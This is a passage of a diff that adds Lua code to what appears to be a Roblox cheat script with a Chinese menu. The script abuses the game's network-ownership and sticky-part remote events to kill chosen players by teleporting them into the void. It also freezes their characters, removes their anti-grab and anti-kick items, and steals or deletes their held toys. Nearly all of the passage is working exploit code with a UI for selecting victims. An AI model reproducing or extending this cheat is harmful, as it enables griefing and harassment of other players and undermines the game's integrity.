+    local wasPlatformStand = (myHum and myHum.PlatformStand) or false
+    local enteredRange = false
+
+    pcall(function()
+        local bv = targetHRP:FindFirstChild("SuctionBodyVelocity")
+        if bv then bv:Destroy() end
+        local gyro = targetHRP:FindFirstChild("FaceGyro")
+        if gyro then gyro:Destroy() end
+
+        if myHum then
+            myHum.PlatformStand = true
+        end
+
+        for _ = 1, 12 do
+            local _, _, curHRP = CorePkg.getLocalParts()
+            if not curHRP or not curHRP.Parent or not targetHRP.Parent then break end
+            CorePkg.zeroVelocity(curHRP)
+            curHRP.CFrame = CFrame.new(targetHRP.Position)
+            if isWithin1x1Range(curHRP, targetHRP) then
+                enteredRange = true
+                break
+            end
+            aa3.RenderStepped:Wait()
+        end
+
+        if enteredRange and targetHRP.Parent then
+            if aa6 then
+                platformStandTrackedPlayers[targetName] = true
+                setTargetFrozenState(targetPlayer, true)
+            end
+            CorePkg.claimOwner(targetHRP, 5, 0.015)
+
+            task.wait(0.2)
+            CorePkg.removeGrabLines(targetPlayer.Character)
+
+            if onGrabbedCallback and targetHRP and targetHRP.Parent then
+                onGrabbedCallback()
+            end
+        end
+
+        local _, curHum = CorePkg.getLocalParts()
+        if curHum then
+            curHum.PlatformStand = false
+        end
+        for _ = 1, 6 do
+            local _, _, latestHRP = CorePkg.getLocalParts()
+            if latestHRP and latestHRP.Parent then
+                CorePkg.zeroVelocity(latestHRP)
+                latestHRP.CFrame = returnCFrame
+            end
+            aa3.RenderStepped:Wait()
+        end
+
+        local _, finalHum, finalHRP = CorePkg.getLocalParts()
+        if finalHRP and finalHRP.Parent then
+            CorePkg.zeroVelocity(finalHRP)
+            finalHRP.CFrame = returnCFrame
+        end
+        if finalHum and finalHum.Parent then
+            finalHum.PlatformStand = wasPlatformStand
+        end
+    end)
+
+    return enteredRange
+end
+
+-- =========================================================
+-- ⚔️ 站立殺 V1（列表模式內執行）
+-- =========================================================
+local function getStandKillParts(player)
+    local char = player and player.Character
+    if not char then return nil end
+    local head = char:FindFirstChild("Head")
+    local hrp = char:FindFirstChild("HumanoidRootPart")
+    local hum = char:FindFirstChildOfClass("Humanoid")
+    if head and hrp and hum and hum.Health > 0 then
+        return char, head, hrp, hum
+    end
+    return nil
+end
+
+local function claimStandKillOwner(part, hrp, timeout)
+    local ownerRemote = aa11 or (aa5 and aa5:FindFirstChild("SetNetworkOwner"))
+    if not ownerRemote or not part or not hrp then return false end
+    local start = tick()
+    while tick() - start < (timeout or 1.2) do
+        pcall(function()
+            ownerRemote:FireServer(part, part.CFrame)
+        end)
+        local owner = part:FindFirstChild("PartOwner")
+        if owner then
+            if owner:IsA("ObjectValue") and owner.Value == aa4 then
+                return true
+            elseif owner.Value == aa4.Name then
+                return true
+            end
+        end
+        aa3.Heartbeat:Wait()
+    end
+    return false
+end
+
+local function executeStandKillV1(idx, targetPlayer, targetHRP)
+    if not aa6 or selectedMode ~= "站立殺 V1" then return end
+    if not targetPlayer or not targetHRP or not targetHRP.Parent then return end
+    if not isTargetInActiveList(targetPlayer.Name) then return end
+
+    local targetName = targetPlayer.Name
+    if standKillRunning[targetName] then return end
+
+    local now = tick()
+    if (lastStandKillTimes[targetName] or 0) > (now - 0.55) then return end
+    lastStandKillTimes[targetName] = now
+    standKillRunning[targetName] = true
+
+    task.spawn(function()
+        pcall(function()
+            local myChar, _, myHRP, myHum = getStandKillParts(aa4)
+            local _, tHead, tHRP, tHum = getStandKillParts(targetPlayer)
+            if not (myChar and myHRP and myHum and tHead and tHRP and tHum) then
+                return
+            end
+
+            local inPlot = targetPlayer:FindFirstChild("InPlot")
+            if inPlot and inPlot.Value then
+                return
+            end
+
+            local savedAnchorPos = idx and anchorPositions[idx]
+            local oldCFrame = savedAnchorPos and CFrame.new(savedAnchorPos) or myHRP.CFrame
+            local oldDestroyHeight = aa82.FallenPartsDestroyHeight
+            local wasPlatformStand = myHum.PlatformStand
+
+            myHum.PlatformStand = true
+            myHRP.CFrame = tHRP.CFrame * CFrame.new(0, -1.5, 3)
+            myHRP.AssemblyLinearVelocity = Vector3.zero
+            myHRP.AssemblyAngularVelocity = Vector3.zero
+
+            local gotOwner = claimStandKillOwner(tHead, myHRP, 1.0) or claimStandKillOwner(tHRP, myHRP, 1.0)
+
+            if myHRP and myHRP.Parent then
+                myHRP.CFrame = oldCFrame
+                myHRP.AssemblyLinearVelocity = Vector3.zero
+                myHRP.AssemblyAngularVelocity = Vector3.zero
+            end
+            if myHum and myHum.Parent then
+                myHum.PlatformStand = wasPlatformStand
+            end
+
+            if gotOwner and tHRP and tHRP.Parent then
+                CorePkg.removeGrabLines(targetPlayer.Character)
+                tHRP.CFrame = CFrame.new(0, -50000, 0)
+                tHRP.AssemblyLinearVelocity = Vector3.zero
+                task.wait(0.1)
+                aa82.FallenPartsDestroyHeight = -45000
+                task.wait(0.05)
+                aa82.FallenPartsDestroyHeight = oldDestroyHeight
+            end
+        end)
+        standKillRunning[targetName] = nil
+    end)
+end
+
+-- =========================================================
+-- 🛡️ 無敵擊殺 (先執行過去抓的檢測 -> ToolPencil + StickyPartEvent 黏附擊殺)
+-- =========================================================
+local function getSpawnedToysFolder()
+    return aa82:FindFirstChild(aa4.Name .. "SpawnedInToys")
+end
+
+local function destroyAllPencils()
+    local folder = getSpawnedToysFolder()
+    if not folder then return end
+    for _, child in ipairs(folder:GetChildren()) do
+        if child.Name == "ToolPencil" then
+            CorePkg.destroyToyByName("ToolPencil", child)
+        end
+    end
+end
+
+local function countPencils()
+    local folder = getSpawnedToysFolder()
+    if not folder then return 0 end
+    local count = 0
+    for _, child in ipairs(folder:GetChildren()) do
+        if child.Name == "ToolPencil" then
+            count = count + 1
+        end
+    end
+    return count
+end
+
+local function isPencilWeldedToTarget(targetPlayer)
+    local folder = getSpawnedToysFolder()
+    if not folder or not targetPlayer or not targetPlayer.Character then return false end
+    local targetHead = targetPlayer.Character:FindFirstChild("Head")
+    if not targetHead then return false end
+
+    for _, child in ipairs(folder:GetChildren()) do
+        if child.Name == "ToolPencil" then
+            local stickyPart = child:FindFirstChild("StickyPart")
+            if stickyPart then
+                local weld = stickyPart:FindFirstChild("StickyWeld")
+                if weld and weld.Part1 == targetHead then
+                    return true
+                end
+            end
+        end
+    end
+    return false
+end
+
+local function spawnToolPencil()
+    local _, _, hrp = CorePkg.getLocalParts()
+    if not hrp then return nil end
+
+    local spawnPos = hrp.CFrame * CFrame.new(0, 14, 20)
+    local menuToysFolder = aa2:FindFirstChild("MenuToys")
+    local spawnRemote = menuToysFolder and menuToysFolder:FindFirstChild("SpawnToyRemoteFunction")
+    if not spawnRemote then return nil end
+
+    local folder = getSpawnedToysFolder()
+    if not folder then return nil end
+
+    local spawned = nil
+    local conn = folder.ChildAdded:Connect(function(child)
+        if child.Name == "ToolPencil" then
+            spawned = child
+        end
+    end)
+
+    task.spawn(function()
+        pcall(function()
+            spawnRemote:InvokeServer("ToolPencil", spawnPos, Vector3.zero)
+        end)
+    end)
+
+    local start = tick()
+    repeat
+        task.wait(0.05)
+    until spawned or (tick() - start) > 3
+
+    if conn then
+        pcall(function() conn:Disconnect() end)
+    end
+
+    return spawned
+end
+
+local function setNetworkOwnerPencil(part)
+    if not part then return end
+    local grabEvents = aa2:FindFirstChild("GrabEvents")
+    local setNet = grabEvents and grabEvents:FindFirstChild("SetNetworkOwner")
+    if not setNet then return end
+
+    pcall(function()
+        for _ = 1, 5 do
+            setNet:FireServer(part, part.CFrame)
+        end
+    end)
+end
+
+local function applyPencilStickyToHead(targetPlayer)
+    if not targetPlayer or not targetPlayer.Character then return false end
+    local targetHead = targetPlayer.Character:FindFirstChild("Head")
+    if not targetHead then return false end
+
+    local pencil = spawnToolPencil()
+    if not pencil then return false end
+
+    local soundPart = pencil:FindFirstChild("SoundPart")
+    local stickyPart = pencil:FindFirstChild("StickyPart")
+
+    if soundPart then
+        setNetworkOwnerPencil(soundPart)
+    end
+
+    task.wait(0.05)
+
+    if stickyPart then
+        local stickyEvent = aa2:FindFirstChild("PlayerEvents") and aa2.PlayerEvents:FindFirstChild("StickyPartEvent")
+        if stickyEvent then
+            pcall(function()
+                stickyEvent:FireServer(stickyPart, targetHead, CFrame.new(0, 0/0, 0))
+                stickyEvent:FireServer(stickyPart, targetHead, CFrame.new(0, 0/0, 0))
+            end)
+            return true
+        end
+    end
+    return false
+end
+
+local function doStickyForTarget(targetPlayer)
+    if not targetPlayer or not targetPlayer.Character then return false end
+    local targetHead = targetPlayer.Character:FindFirstChild("Head")
+    if not targetHead then return false end
+
+    destroyAllPencils()
+    task.wait(0.05)
+
+    local ok = applyPencilStickyToHead(targetPlayer)
+    if not ok then return false end
+
+    task.wait(0.5)
+
+    if not isPencilWeldedToTarget(targetPlayer) then
+        destroyAllPencils()
+        task.wait(0.05)
+        applyPencilStickyToHead(targetPlayer)
+    end
+
+    return true
+end
+
+local function executeInvincibleKill(idx, targetPlayer, targetHRP)
+    if not aa6 or selectedMode ~= "無敵擊殺" then return end
+    if not targetPlayer or not targetHRP or not targetHRP.Parent then return end
+    if not isTargetInActiveList(targetPlayer.Name) then return end
+
+    local targetName = targetPlayer.Name
+    if invincibleKillRunning[targetName] then return end
+
+    local now = tick()
+    if (lastInvincibleKillTimes[targetName] or 0) > (now - 1.5) then return end
+    lastInvincibleKillTimes[targetName] = now
+    invincibleKillRunning[targetName] = true
+
+    task.spawn(function()
+        pcall(function()
+            local grabbed = detectAndGrabPastTarget(idx, targetPlayer, targetHRP, nil)
+            if not grabbed or not targetHRP or not targetHRP.Parent then
+                invincibleKillRunning[targetName] = nil
+                return
+            end
+
+            local count = countPencils()
+            if count == 0 then
+                doStickyForTarget(targetPlayer)
+            elseif count >= 2 then
+                destroyAllPencils()
+                task.wait(0.05)
+                doStickyForTarget(targetPlayer)
+            elseif count == 1 then
+                if not isPencilWeldedToTarget(targetPlayer) then
+                    doStickyForTarget(targetPlayer)
+                end
+            end
+        end)
+        invincibleKillRunning[targetName] = nil
+    end)
+end
+
+-- =========================================================
+-- 超級擊殺：進入目標 1x1 範圍抓目標 -> 等 0.2 秒刪線 -> 立即將目標驅幹傳送至 -1000000 -> 自己回原位
+-- =========================================================
+local function executeSuperKill(idx, targetPlayer, targetHRP)
+    if not targetPlayer or not targetHRP or not targetHRP.Parent then return end
+    local targetName = targetPlayer.Name
+    if superKillRunning[targetName] then return end
+
+    local now = tick()
+    if (lastSuperKillTimes[targetName] or 0) > (now - 1.5) then return end
+    lastSuperKillTimes[targetName] = now
+    superKillRunning[targetName] = true
+
+    task.spawn(function()
+        detectAndGrabPastTarget(idx, targetPlayer, targetHRP, function()
+            if targetHRP and targetHRP.Parent then
+                targetHRP.CFrame = CFrame.new(targetHRP.Position.X, -1000000, targetHRP.Position.Z)
+                CorePkg.zeroVelocity(targetHRP)
+                CorePkg.claimOwner(targetHRP, 2, 0.01)
+            end
+        end)
+
+        superKillRunning[targetName] = nil
+    end)
+end
+
+local function spawnToy(toyName)
+    if not aa10 or not toyName then return nil end
+
+    local char = aa4.Character or aa4.CharacterAdded:Wait()
+    local hrp = char and char:FindFirstChild("HumanoidRootPart")
+    if not hrp or not hrp:IsA("BasePart") then return nil end
+
+    local inPlot = aa4:FindFirstChild("InPlot")
+    local inOwnedPlot = aa4:FindFirstChild("InOwnedPlot")
+    local canSpawnToy = aa4:FindFirstChild("CanSpawnToy")
+
+    local waitCount = 0
+    while (inPlot and inOwnedPlot and inPlot.Value and not inOwnedPlot.Value) and waitCount < 50 do
+        task.wait(0.1)
+        waitCount = waitCount + 1
+    end
+
+    waitCount = 0
+    while (canSpawnToy and not canSpawnToy.Value) and waitCount < 50 do
+        task.wait(0.1)
+        waitCount = waitCount + 1
+    end
+
+    local spawnCF = hrp.CFrame * CFrame.new(0, 14, 20)
+    local plotItems = workspace:FindFirstChild("PlotItems")
+    local toyFolder = workspace:FindFirstChild(aa4.Name .. "SpawnedInToys")
+        or (plotItems and plotItems:FindFirstChild("Plot1"))
+        or workspace
+
+    local spawnedObj = nil
+    local conn = toyFolder.ChildAdded:Connect(function(child)
+        if child and child.Name == toyName then
+            spawnedObj = child
+        end
+    end)
+
+    task.spawn(function()
+        pcall(function()
+            aa10:InvokeServer(toyName, spawnCF, Vector3.zero)
+        end)
+    end)
+
+    local startTime = tick()
+    repeat
+        task.wait(0.05)
+    until spawnedObj or (tick() - startTime) > 5
+
+    if conn then conn:Disconnect() end
+    return spawnedObj
+end
+
+local function ensurePaletteBodyVelocity(soundPart)
+    if not soundPart or not soundPart:IsA("BasePart") then return end
+    local bv = CorePkg.getOrCreateBodyVelocity(soundPart, "KickRagdollBV")
+    if bv then
+        pcall(function()
+            bv.MaxForce = Vector3.new(0, math.huge, 0)
+            bv.Velocity = Vector3.new(0, 1e9, 0)
+        end)
+    end
+end
+
+local function spawnKickPalette(idx)
+    if not idx or spawningPalettes[idx] then return nil end
+    spawningPalettes[idx] = true
+
+    local palette = spawnToy("PalletLightBrown")
+    if not palette then
+        spawningPalettes[idx] = false
+        return nil
+    end
+
+    local soundPart = waitForChildSafe(palette, "SoundPart", 5)
+    if not soundPart or not soundPart:IsA("BasePart") then
+        safeDestroyPalette(palette)
+        spawningPalettes[idx] = false
+        return nil
+    end
+
+    local retry = 0
+    repeat
+        CorePkg.claimOwner(soundPart, 1)
+        task.wait(0.05)
+        retry = retry + 1
+    until CorePkg.hasOwner(soundPart) or not aa12.aa13 or retry > 80 or not soundPart.Parent
+
+    if not aa12.aa13 or not CorePkg.hasOwner(soundPart) then
+        safeDestroyPalette(palette)
+        spawningPalettes[idx] = false
+        return nil
+    end
+
+    for _, v in ipairs(palette:GetDescendants()) do
+        if v:IsA("BasePart") then
+            pcall(function()
+                v.CanCollide = false
+                v.Transparency = 0.8
+            end)
+        end
+    end
+
+    pcall(function() palette.Name = "RagdollPalete" end)
+    ensurePaletteBodyVelocity(soundPart)
+
+    spawningPalettes[idx] = false
+    return palette
+end
+
+local function applyPaletteRagdollPulse(idx, palette, targetRoot, targetHum, currentTime)
+    if not palette or not palette:IsDescendantOf(workspace) or not targetRoot then return end
+    local soundPart = palette:FindFirstChild("SoundPart")
+    if not soundPart or not soundPart:IsA("BasePart") then return end
+
+    for _, v in ipairs(palette:GetDescendants()) do
+        if v:IsA("BasePart") then
+            pcall(function() v.CanCollide = false end)
+        end
+    end
+    ensurePaletteBodyVelocity(soundPart)
+    CorePkg.claimOwner(soundPart, 1)
+
+    local ragdolled = targetHum and targetHum:FindFirstChild("Ragdolled")
+    local isRagdolled = (ragdolled and ragdolled:IsA("BoolValue") and ragdolled.Value) or false
+    local lastRefresh = lastPaletteRefreshTimes[idx] or 0
+    local modeChanged = lastAppliedPlankMode[idx] ~= plankOrientationMode
+
+    if modeChanged or (not isRagdolled) or ((currentTime - lastRefresh) >= 0.06) then
+        pcall(function()
+            local baseCF = targetRoot.CFrame * CFrame.new(0, -1.5, 0)
+            if plankOrientationMode == "1. 直式" then
+                soundPart.CFrame = baseCF * CFrame.Angles(math.rad(90), 0, 0)
+            elseif plankOrientationMode == "2. 橫式" then
+                soundPart.CFrame = baseCF * CFrame.Angles(0, math.rad(90), 0)
+            else
+                soundPart.CFrame = baseCF
+            end
+            CorePkg.zeroVelocity(soundPart)
+            CorePkg.claimOwner(soundPart, 1)
+        end)
+        lastAppliedPlankMode[idx] = plankOrientationMode
+        lastPaletteRefreshTimes[idx] = currentTime
+    end
+end
+
+local function setPlankModeInternal(mode)
+    plankOrientationMode = mode
+    lastAppliedPlankMode[1] = nil
+    lastAppliedPlankMode[2] = nil
+end
+
+local function cleanupSingleTarget(targetName)
+    if not targetName then return end
+    voidTimeTracker[targetName] = nil
+    removeGrabLineTimers[targetName] = nil
+    lastTeleportTimes[targetName] = nil
+    lastControlUpdateTimes[targetName] = nil
+    lastSuperKillTimes[targetName] = nil
+    superKillRunning[targetName] = nil
+    invincibleKillRunning[targetName] = nil
+    lastInvincibleKillTimes[targetName] = nil
+    standKillRunning[targetName] = nil
+    lastStandKillTimes[targetName] = nil
+    targetOriginalPositions[targetName] = nil
+
+    if not isTargetInActiveList(targetName) then
+        platformStandTrackedPlayers[targetName] = nil
+        local p = aa1:FindFirstChild(targetName)
+        if p then
+            setTargetFrozenState(p, false)
+        end
+    end
+
+    for idx, name in ipairs(aa14.aa15_list) do
+        if name == targetName then
+            lastPaletteRefreshTimes[idx] = nil
+            lastAppliedPlankMode[idx] = nil
+            anchorPositions[idx] = nil
+            if aa72_palettes[idx] then
+                safeDestroyPalette(aa72_palettes[idx])
+                aa72_palettes[idx] = nil
+            end
+        end
+    end
+end
+
+local function cleanupTargetPhysics()
+    ultraStopFreezeActive = false
+    if aa16["UltraFreezeLoop"] then
+        pcall(function() aa16["UltraFreezeLoop"]:Disconnect() end)
+        aa16["UltraFreezeLoop"] = nil
+    end
+
+    for idx, palette in pairs(aa72_palettes) do
+        if palette then safeDestroyPalette(palette) end
+        aa72_palettes[idx] = nil
+    end
+
+    destroyAllPencils()
+    unfreezeAllTargets()
+
+    spawningPalettes = {}
+    lastPaletteRefreshTimes = {}
+    lastAppliedPlankMode = {}
+    anchorPositions = {}
+    targetOriginalPositions = {}
+    voidTimeTracker = {}
+    removeGrabLineTimers = {}
+    lastTeleportTimes = {}
+    lastControlUpdateTimes = {}
+    lastSuperKillTimes = {}
+    superKillRunning = {}
+    invincibleKillRunning = {}
+    lastInvincibleKillTimes = {}
+    standKillRunning = {}
+    lastStandKillTimes = {}
+    lastPaletteScanTime = 0
+    isGrabbingNow = false
+
+    local playersToRelease = {}
+    for trackedName in pairs(platformStandTrackedPlayers) do
+        playersToRelease[trackedName] = true
+    end
+    for _, targetName in ipairs(aa14.aa15_list) do
+        if targetName then playersToRelease[targetName] = true end
+    end
+
+    for targetName in pairs(playersToRelease) do
+        platformStandTrackedPlayers[targetName] = nil
+        local p = aa1:FindFirstChild(targetName)
+        if p then setTargetFrozenState(p, false) end
+    end
+end
+
+local function destroyPlayerGucci(targetPlayer)
+    if not targetPlayer or targetPlayer == aa4 then return false end
+    local toysFolder = aa82:FindFirstChild(targetPlayer.Name .. "SpawnedInToys")
+    if not toysFolder then return false end
+
+    for _, obj in ipairs(toysFolder:GetChildren()) do
+        if obj and obj.Name == "CreatureBlobman" then
+            local seat = obj:FindFirstChild("VehicleSeat") or obj:FindFirstChildWhichIsA("VehicleSeat", true)
+            local _, myHum, myRoot = CorePkg.getLocalParts()
+            if seat and seat:IsA("VehicleSeat") and myHum and myRoot then
+                local safeSpot = myRoot.CFrame
+                pcall(function()
+                    myRoot.CFrame = seat.CFrame
+                    CorePkg.zeroVelocity(myRoot)
+                    seat:Sit(myHum)
+                end)
+                task.wait(0.3)
+
+                if myHum.SeatPart == seat then
+                    pcall(function() myHum.Sit = false end)
+                    task.wait(0.1)
+                    pcall(function()
+                        if myRoot.Parent then myRoot.CFrame = safeSpot end
+                    end)
+                    task.wait(0.5)
+                    CorePkg.destroyToyByName("CreatureBlobman", obj)
+                    return true
+                else
+                    pcall(function()
+                        if myRoot.Parent then myRoot.CFrame = safeSpot end
+                    end)
+                end
+            end
+        end
+    end
+    return false
+end
+
+local function StartDestroyGucciLoop()
+    while destroyGucciActive do
+        for _, targetName in ipairs(aa14.aa15_list) do
+            if targetName then
+                local player = aa1:FindFirstChild(targetName)
+                if player and player.Character then
+                    destroyPlayerGucci(player)
+                end
+            end
+        end
+        task.wait(2)
+    end
+end
+
+local function RemoveAntiKickFunction()
+    local toyNames = { "NinjaKunai", "SpookyCandle1", "ClockAlarm", "FoodDonut", "FoodPlate", "NinjaShuriken", "AntiKick" }
+    local setOwner = aa11
+
+    while antiAntiKickActive do
+        if not setOwner or not setOwner.Parent then
+            local grabEvents = aa2:FindFirstChild("GrabEvents")
+            setOwner = grabEvents and grabEvents:FindFirstChild("SetNetworkOwner")
+        end
+
+        if not setOwner then
+            task.wait(0.15)
+        else
+            for _, targetName in ipairs(aa14.aa15_list) do
+                if targetName then
+                    local target = aa1:FindFirstChild(targetName)
+                    local spawned = target and aa82:FindFirstChild(target.Name .. "SpawnedInToys")
+                    if spawned then
+                        for _, toyName in ipairs(toyNames) do
+                            local toy = spawned:FindFirstChild(toyName)
+                            local part = toy and toy:FindFirstChild("SoundPart")
+                            if part and part:IsA("BasePart") then
+                                pcall(function() setOwner:FireServer(part, part.CFrame) end)
+                                pcall(function()
+                                    if CorePkg.hasOwner(part) and part.Parent then
+                                        part.CFrame = CFrame.new(0, 1000, 0)
+                                    end
+                                end)
+                            end
+                        end
+                    end
+                end
+            end
+            task.wait(0.05)
+        end
+    end
+end
+
+-- =========================================================
+-- 🧤 破壞 / 搶奪手持物模組
+-- =========================================================
+local HoldablesPkg = {}
+
+function HoldablesPkg.getActiveTargets()
+    local list = {}
+    for _, targetName in ipairs(aa14.aa15_list) do
+        if targetName and targetName ~= "" then
+            local plr = aa1:FindFirstChild(targetName)
+            if plr and plr ~= aa4 then
+                table.insert(list, plr)
+            end
+        end
+    end
+    if #list == 0 then
+        for _, plr in ipairs(aa1:GetPlayers()) do
+            if plr and plr ~= aa4 then
+                table.insert(list, plr)
+            end
+        end
+    end
+    return list
+end
+
+function HoldablesPkg.processHoldable(v32, char, v29, modeOverride)
+    if not v32 or not v32.Parent then return false end
+    local holdPart = v32:FindFirstChild("HoldPart")
+    if not holdPart or v32.Name == "Broken" then return false end
+
+    local holdItemRemoteFunction = holdPart:FindFirstChild("HoldItemRemoteFunction")
+    local dropItemRemoteFunction = holdPart:FindFirstChild("DropItemRemoteFunction")
+    local rigidConstraint = holdPart:FindFirstChild("RigidConstraint")
+
+    if not (holdItemRemoteFunction and dropItemRemoteFunction and rigidConstraint) then
+        return false
+    end
+
+    local now2 = tick()
+    while true do
+        task.wait()
+        pcall(function()
+            holdItemRemoteFunction:InvokeServer(v32, char)
+        end)
+        if not (not char or not char.Parent or not v29 or v29.Health <= 0 or not v32 or not v32.Parent or rigidConstraint.Attachment1 or tick() - now2 > 1) then
+            continue
+        end
+        break
+    end
+
+    local att1 = rigidConstraint.Attachment1
+    local ownerChar = att1 and att1.Parent and att1.Parent.Parent
+    if rigidConstraint and rigidConstraint.Parent and ownerChar and ownerChar.Name == aa4.Name then
+        local activeMode = modeOverride or StealMode or StealHodlablesMode or "Break"
+        if activeMode == "Hold" then
+            pcall(function() v32.Name = "Broken" end)
+        elseif activeMode == "Break" then
+            pcall(function()
+                v32.Name = "Broken"
+                dropItemRemoteFunction:InvokeServer(v32)
+            end)
+        elseif activeMode == "Delete" then
+            pcall(function()
+                dropItemRemoteFunction:InvokeServer(v32, CFrame.new(0, -5000, 0), Vector3.zero)
+            end)
+            task.wait(0.1)
+        end
+        return true
+    end
+
+    return false
+end
+
+function HoldablesPkg.runOnce(modeOverride)
+    local char, hum = CorePkg.getLocalParts()
+    if not char or not hum or hum.Health <= 0 then
+        CorePkg.notify("破壞手持物", "角色尚未就緒，無法執行。", 3)
+        return 0
+    end
+
+    local processedCount = 0
+    local targets = HoldablesPkg.getActiveTargets()
+    for _, v30 in ipairs(targets) do
+        local toysFolder = aa82:FindFirstChild(v30.Name .. "SpawnedInToys")
+        if toysFolder then
+            for _, v32 in ipairs(toysFolder:GetChildren()) do
+                if v32:FindFirstChild("HoldPart") and v32.Name ~= "Broken" then
+                    if HoldablesPkg.processHoldable(v32, char, hum, modeOverride or "Break") then
+                        processedCount = processedCount + 1
+                    end
+                end
+            end
+        end
+    end
+
+    CorePkg.notify("破壞手持物", "已完成手持物處理（共處理 " .. processedCount .. " 件）。", 3)
+    return processedCount
+end
+
+function HoldablesPkg.startLoop()
+    if aa16["StealHoldablesLoop"] then return end
+    aa16["StealHoldablesLoop"] = task.spawn(function()
+        while StealHodlablesEnabled and task.wait() do
+            if not StealHodlablesEnabled then break end
+            local char, hum = CorePkg.getLocalParts()
+            if char and hum and hum.Health > 0 then
+                local targets = HoldablesPkg.getActiveTargets()
+                for _, v30 in ipairs(targets) do
+                    if not StealHodlablesEnabled then break end
+                    local toysFolder = aa82:FindFirstChild(v30.Name .. "SpawnedInToys")
+                    if toysFolder then
+                        for _, v32 in ipairs(toysFolder:GetChildren()) do
+                            if not StealHodlablesEnabled then break end
+                            if v32:FindFirstChild("HoldPart") and v32.Name ~= "Broken" then
+                                HoldablesPkg.processHoldable(v32, char, hum, StealMode)
+                            end
+                        end
+                    end
+                end
+            end
+        end
+        aa16["StealHoldablesLoop"] = nil
+    end)
+end
+
+-- =========================================================
+-- UI 介面建構
+-- =========================================================
+local aa56 = aa:MakeWindow({ Name = "滅_世腳本👁", HidePremium = true, SaveConfig = false })
+local aa57 = aa56:MakeTab({ Name = "功能主頁😈", Icon = "rbxassetid://4483345998" })
+
+aa57:AddDropdown({
+    Name = "選擇模式（Mode）",
+    Default = "滅世踢 👁",
+    Options = { "滅世踢 👁", "站立殺 V1", "無敵擊殺", "超級擊殺 (1x1抓取傳送-1e6並刪線)" },
+    Callback = function(val)
+        if val then selectedMode = val end
+        cleanupTargetPhysics()
+        syncPlatformStandWithTargetList()
+    end
+})
+
+aa57:AddButton({
+    Name = "破壞手持物 (Break Holdables)",
+    Callback = function()
+        task.spawn(function()
+            HoldablesPkg.runOnce("Break")
+        end)
+    end
+})
+
+aa57:AddDropdown({
+    Name = "Steal Mode",
+    Default = "Hold",
+    Options = { "Hold", "Break", "Delete" },
+    Callback = function(arg)
+        if arg then
+            StealMode = arg
+            StealHodlablesMode = arg
+        end
+    end
+})
+
+aa57:AddToggle({
+    Name = "Steal Holdables",
+    Default = false,
+    Callback = function(arg)
+        StealHodlablesEnabled = arg
+        if StealHodlablesEnabled then
+            HoldablesPkg.startLoop()
+        else
+            aa16["StealHoldablesLoop"] = nil
+        end
+    end
+})
+
+aa57:AddToggle({
+    Name = "無限癱軟 (Infinity PlatformStand)",
+    Default = true,
+    Callback = function(state)
+        infinitePlatformStandToggle = state
+        syncPlatformStandWithTargetList()
+    end
+})
+
+aa57:AddToggle({
+    Name = "底層雙態癱軟 (癱軟又非癱軟)",
+    Default = true,
+    Callback = function(state)
+        dualStatePlatformStandToggle = state
+        reapplyEnhancedFreezeToActiveTargets()
+    end
+})
+
+aa57:AddToggle({
+    Name = "增強目標動作凍結 (底層凍結)",
+    Default = true,
+    Callback = function(state)
+        enhancedFreezeToggle = state
+        reapplyEnhancedFreezeToActiveTargets()
+    end
+})
+
+aa57:AddToggle({
+    Name = "硬鎖頭與雙手 CFrame (R6/R15)",
+    Default = true,
+    Callback = function(state)
+        hardLockHeadAndArmsToggle = state
+        reapplyEnhancedFreezeToActiveTargets()
+    end
+})
+
+aa57:AddButton({
+    Name = "目標玩家的動作停止與凍結超強",
+    Callback = function()
+        triggerUltraFreezeForActiveTargets()
+    end
+})
+
+aa57:AddDropdown({
+    Name = "木板狀態 (Plank Orientation)",
+    Default = "3. 原本",
+    Options = { "1. 直式", "2. 橫式", "3. 原本" },
+    Callback = function(val)
+        if val then setPlankModeInternal(val) end
+    end
+})
+
+aa57:AddDropdown({
+    Name = "目標玩家角度調整列表",
+    Default = "2. 原版",
+    Options = { "1. 傾斜45度", "2. 原版", "3. 朝下" },
+    Callback = function(val)
+        if val then
+            targetAngleMode = val
+            for _, targetName in ipairs(aa14.aa15_list) do
+                if targetName and targetName ~= "" then
+                    local tp = aa1:FindFirstChild(targetName)
+                    local _, _, trp = CorePkg.getTargetParts(tp)
+                    if trp then
+                        local gyro = trp:FindFirstChild("FaceGyro")
+                        if gyro and gyro:IsA("BodyGyro") then
+                            pcall(function()
+                                gyro.CFrame = gyro.CFrame * CorePkg.getTargetAngleOffset()
+                            end)
+                        end
+                    end
+                end
+            end
+        end
+    end
+})
+
+aa57:AddToggle({
+    Name = "旋轉踢",
+    Default = false,
+    Callback = function(state)
+        spinKickToggle = state
+        if spinKickToggle then
+            for _, targetName in ipairs(aa14.aa15_list) do
+                if targetName and not targetOriginalPositions[targetName] then
+                    local tp = aa1:FindFirstChild(targetName)
+                    local _, _, tr = CorePkg.getTargetParts(tp)
+                    if tr then
+                        targetOriginalPositions[targetName] = tr.Position
+                    end
+                end
+            end
+        end
+    end
+})
+
+aa57:AddSlider({
+    Name = "旋轉範圍",
+    Min = 2,
+    Max = 50,
+    Default = spinKickRadius,
+    Color = Color3.fromRGB(220, 40, 40),
+    Increment = 1,
+    ValueName = "格",
+    Callback = function(val) spinKickRadius = val end
+})
+
+aa57:AddSlider({
+    Name = "旋轉速度",
+    Min = 1,
+    Max = 25,
+    Default = spinKickSpeed,
+    Color = Color3.fromRGB(220, 40, 40),
+    Increment = 0.5,
+    ValueName = "速",
+    Callback = function(val) spinKickSpeed = val end
+})
+
+aa57:AddToggle({
+    Name = "☆ 刪除目標超級防抓 (Anti-Grab / Clear Toys)",
+    Default = false,
+    Callback = function(state)
+        destroyGucciActive = state
+        if destroyGucciActive then task.spawn(StartDestroyGucciLoop) end
+    end
+})
+
+aa57:AddToggle({
+    Name = "☆ 刪除目標防踢/食物道具 (Remove Anti-Kick)",
+    Default = false,
+    Callback = function(state)
+        antiAntiKickActive = state
+        if antiAntiKickActive then task.spawn(RemoveAntiKickFunction) end
+    end
+})
+
+local targetDropdowns = {}
+
+local function clearTargetSlot(slotIdx)
+    local previousTargetName = aa14.aa15_list[slotIdx]
+    aa7_targets[slotIdx] = ""
+    aa14.aa15_list[slotIdx] = nil
+    if previousTargetName then
+        cleanupSingleTarget(previousTargetName)
+    end
+    syncPlatformStandWithTargetList()
+end
+
+for i = 1, 2 do
+    targetDropdowns[i] = aa57:AddDropdown({
+        Name = "Target Player " .. i,
+        Default = "",
+        Options = aa18(),
+        Callback = function(aa59)
+            local previousTargetName = aa14.aa15_list[i]
+
+            if not aa59 or aa59 == "" then
+                clearTargetSlot(i)
+                return
+            end
+
